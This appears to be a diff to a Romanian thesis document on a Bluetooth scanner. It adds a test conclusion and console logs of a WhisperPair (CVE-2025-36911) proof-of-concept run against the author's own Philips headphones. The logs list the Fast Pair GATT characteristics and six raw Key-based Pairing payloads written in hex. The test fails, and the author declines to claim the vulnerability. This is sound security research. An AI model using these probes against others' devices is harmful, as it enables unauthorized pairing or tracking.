@@ -1016,6 +1016,29 @@ Aceste modificări nu schimbă ținta și nu adaugă acțiuni suplimentare asupr
 
 Observație din teste: adresa BLE se rotește (`F7C0...` → `DF54...` → `DBD6...`), iar valoarea raportată ca `FastPair_ModelID` diferă la fiecare rulare (`0x0A4000`, `0x084000`, `0x23C1A9`). Model ID-ul rămâne doar semnal de triaj, **nu** identitate stabilă; filtrul pe sufixul `2CE2AD64` este mai fiabil.
 
+### 5.7 Concluzia testelor finale — Philips TAT3509
+
+**Data:** 2026-12-01. **Dispozitiv:** propriul Philips TAT3509, identificat prin sufixul `2CE2AD64` (adresa BLE se rotește la fiecare sesiune: `F7C0…` → `DF54…` → `DBD6…` → `EB8E…` → `E38A…`).
+
+| Verificare | Rezultat |
+|---|---|
+| `dotnet run -- --whisper-selftest` | **20/20 OK** |
+| Caracteristici `0xFE2C` | `1233 Read`, `1234 Write+Notify`, `1235 Write+Notify`, `1236 Write`, `1237 Write+Notify`, `2A26 Read` |
+| CCCD | `Notify: Success` pe `1234`, `1235`, `1237` |
+| Strategii RAW testate | `0x11`, `0x0A`, `0x10`, `0x00`, `0x01`, `0x11+seeker` (6/6) |
+| Scrieri | **6/6 acceptate** |
+| Notificări în 12 s | **0** |
+| Răspuns final PoC | `0/1 răspunsuri pozitive` |
+| Triaj după PoC | `Candidat`, nu `Probabil` |
+
+Testul de control a fost făcut cu căștile în **pairing mode** (lumină albastră) și tot nu a apărut răspunsul. Deci nu e o problemă de abonare, de timeout sau de stare pairing.
+
+**Interpretare:** specificația Google cere ca Providerul să decripteze cererea Key-based Pairing cu AES-128 folosind cheia Anti-Spoofing (ECDH cu cheia publică) sau un Account Key persistat; dacă decriptarea eșuează, scrierea e ignorată. Cererile noastre RAW sunt în clar, deci un dispozitiv care implementează corect criptarea le ignoră — exact comportamentul observat. PoC-urile publice găsesc dispozitive care sar peste decriptare; **acest Philips TAT3509 nu pare să fie din acea categorie**.
+
+**Concluzie pentru lucrare:** avem confirmate expunerea Fast Pair (`0xFE2C`), citirea neautentificată a Model ID (`FE2C1233`) și scrierea neautentificată pe `FE2C1234`, dar **nu avem dovada bypass-ului WhisperPair (CVE-2025-36911)**. Nu declarăm vulnerabilitate confirmată. Flagul `WhisperPairActiveConfirmed` rămâne `false`, iar `WHISPERPAIR-GFPS` rămâne la nivelul `Candidat`.
+
+**Ce rămâne deschis:** varianta criptată din paper (§4) — ECDH P-256 + AES-128-ECB — necesită cheia publică Anti-Spoofing pentru Model ID-ul real. Valorile raportate de advertising (`0x0A4000`, `0x084000`, `0x23C1A9`) nu sunt stabile, deci Model ID-ul trebuie citit din `FE2C1233`, nu dedus din advertising. Fără această cheie, testul complet nu poate rula.
+
 ## COD
 
 "\alpha01\ActiveDetection\ActiveGattProber.cs"
@@ -3768,4 +3791,102 @@ D:\GoCrazy\Licenta\Lectura\alpha01>dotnet run -- --whisper-poc=2CE2AD64
 [DB] Salvat in D:\GoCrazy\Licenta\Lectura\alpha01\bin\Debug\net10.0-windows10.0.19041.0\devices_db.json
 
 [WHISPER-POC] Finalizat: 0/1 răspunsuri pozitive.
+
+D:\GoCrazy\Licenta\Lectura\alpha01>dotnet run -- --whisper-selftest
+[WHISPER-POC] Teste deterministe (fără hardware Bluetooth):
+  OK   RAW.request.length
+  OK   RAW.type
+  OK   RAW.flags
+  OK   RAW.address
+  OK   RAW.salt.is.nonzero
+  OK   RAW.secret.padding
+  OK   RETRO.flags
+  OK   RETRO.seeker
+  OK   RETRO.secret.length
+  OK   EXT.flags
+  OK   NOFLAGS.flags
+  OK   NOFLAGS.address
+  OK   BONDONLY.flags
+  OK   BONDONLY.salt
+  OK   parse.standard
+  OK   parse.extended
+  OK   parse.encrypted
+  OK   aes.nist.vector
+  OK   aes.roundtrip
+  OK   crypto.session.key
+[WHISPER-POC] 20/20 teste trecute.
+
+D:\GoCrazy\Licenta\Lectura\alpha01>dotnet run -- --scan=10 --whisper-poc=2CE2AD64
+[CONECTAT] Nu exista niciun dispozitiv Bluetooth conectat la laptop in acest moment.
+[LOOKUP] Bluetooth SIG incarcat: 4071 companii.
+[LOOKUP] OUI incarcat: 40765 prefixe.
+[DB] Istoric incarcat: 28 dispozitive.
+[INFO] Scanare pasivă BLE (WinRT). BR/EDR Inquiry nu este suportat nativ.
+[DB] Salvat in D:\GoCrazy\Licenta\Lectura\alpha01\bin\Debug\net10.0-windows10.0.19041.0\devices_db.json
+[PASIV] Finalizat in 10134 ms | observate: 13, persistate: 10, rotative ignorate: 3.
+[REZULTAT] Dispozitive in sesiune: 10 (afisate/analizate: 1)
+[RECON] Reguli incarcate: 9 din vulnerabilities.json
+
+=================================================================
+ REZULTAT TRIAJ PASIV (RECON): 1 candidati din 1 dispozitive
+=================================================================
+[TARGET] (fara nume) (E38A2CE2AD64) | BLE (advertising pasiv) | RSSI: -56 dBm
+   -> [Candidat] WhisperPair (Google Fast Pair Pairing-State Bypass) (CVE-2025-36911)
+      Semnale: Service UUID: 0000fe2c-0000-1000-8000-00805f9b34fb; Service UUID: FastPair_ModelID:0x23C1A9; Google Fast Pair Model ID detectat: FastPair_ModelID:0x23C1A9
+      Pas activ: Sondă activă GATT: Tentativă de citire a caracteristicilor din serviciul 0xFE2C fără ca dispozitivul să fie în mod de pairing. Succesul indică lipsa validării stării.
+=================================================================
+[RECON] Candidati salvati in: D:\GoCrazy\Licenta\Lectura\alpha01\bin\Debug\net10.0-windows10.0.19041.0\recon_targets.json
+
+[WHISPER-POC] Test Key-based Pairing (CVE-2025-36911).
+[WHISPER-POC] DOAR pe dispozitive proprii. Nu se face pairing BR/EDR, nu se scrie Account Key.
+
+[WHISPER-POC] Țintă: E38A2CE2AD64 ((fara nume))
+  Connectable(advertising): True - se încearcă oricum, conform paperului.
+  -> [WHISPER-POC] Conectare BLE la E38A2CE2AD64 (Random)...
+  -> [WHISPER-POC] Caracteristici 0xFE2C (diagnostic):
+     fe2c1233-8366-4814-8eb0-01de32100bea | Read
+     fe2c1234-8366-4814-8eb0-01de32100bea | Write, Notify
+     fe2c1235-8366-4814-8eb0-01de32100bea | Write, Notify
+     fe2c1236-8366-4814-8eb0-01de32100bea | Write
+     fe2c1237-8366-4814-8eb0-01de32100bea | Write, Notify
+     00002a26-0000-1000-8000-00805f9b34fb | Read
+  -> [WHISPER-POC] CCCD fe2c1234-8366-4814-8eb0-01de32100bea -> Notify: Success
+  -> [WHISPER-POC] CCCD fe2c1235-8366-4814-8eb0-01de32100bea -> Notify: Success
+  -> [WHISPER-POC] CCCD fe2c1237-8366-4814-8eb0-01de32100bea -> Notify: Success
+  -> [WHISPER-POC] RawKbp: scriere 0011E38A2CE2AD648E4348CBFB7CDA6B
+  -> [WHISPER-POC] Retroactive: scriere 000AE38A2CE2AD64000000000000E5B0
+  -> [WHISPER-POC] Extended: scriere 0010E38A2CE2AD645F4FD1DE1FD44780
+  -> [WHISPER-POC] NoFlags: scriere 0000E38A2CE2AD64893FB327088ADB1B
+  -> [WHISPER-POC] InitiateBondingOnly: scriere 0001E38A2CE2AD64296DF88FF8C14727
+  -> [WHISPER-POC] RawWithSeeker: scriere 0011E38A2CE2AD640000000000006D85
+  -> [WHISPER-POC] conectare 1/3: OK
+  -> [WHISPER-POC] RawKbp: scriere acceptată
+  -> [WHISPER-POC] RawKbp: fără răspuns în 12s
+  -> [WHISPER-POC] Retroactive: scriere acceptată
+  -> [WHISPER-POC] Retroactive: fără răspuns în 12s
+  -> [WHISPER-POC] Extended: scriere acceptată
+  -> [WHISPER-POC] Extended: fără răspuns în 12s
+  -> [WHISPER-POC] NoFlags: scriere acceptată
+  -> [WHISPER-POC] NoFlags: fără răspuns în 12s
+  -> [WHISPER-POC] InitiateBondingOnly: scriere acceptată
+  -> [WHISPER-POC] InitiateBondingOnly: fără răspuns în 12s
+  -> [WHISPER-POC] RawWithSeeker: scriere acceptată
+  -> [WHISPER-POC] RawWithSeeker: fără răspuns în 12s
+[DB] Salvat in D:\GoCrazy\Licenta\Lectura\alpha01\bin\Debug\net10.0-windows10.0.19041.0\devices_db.json
+
+[WHISPER-POC] Finalizat: 0/1 răspunsuri pozitive.
+
+[RECON] Triaj după PoC WhisperPair...
+[RECON] Reguli incarcate: 9 din vulnerabilities.json
+
+=================================================================
+ REZULTAT TRIAJ PASIV (RECON): 1 candidati din 1 dispozitive
+=================================================================
+[TARGET] (fara nume) (E38A2CE2AD64) | BLE (advertising pasiv) | RSSI: -56 dBm
+   -> [Candidat] WhisperPair (Google Fast Pair Pairing-State Bypass) (CVE-2025-36911)
+      Semnale: Service UUID: 0000fe2c-0000-1000-8000-00805f9b34fb; Service UUID: FastPair_ModelID:0x23C1A9; Google Fast Pair Model ID detectat: FastPair_ModelID:0x23C1A9
+      Pas activ: Sondă activă GATT: Tentativă de citire a caracteristicilor din serviciul 0xFE2C fără ca dispozitivul să fie în mod de pairing. Succesul indică lipsa validării stării.
+=================================================================
+[RECON] Candidati actualizati salvati in: D:\GoCrazy\Licenta\Lectura\alpha01\bin\Debug\net10.0-windows10.0.19041.0\recon_targets.json
+
 ```
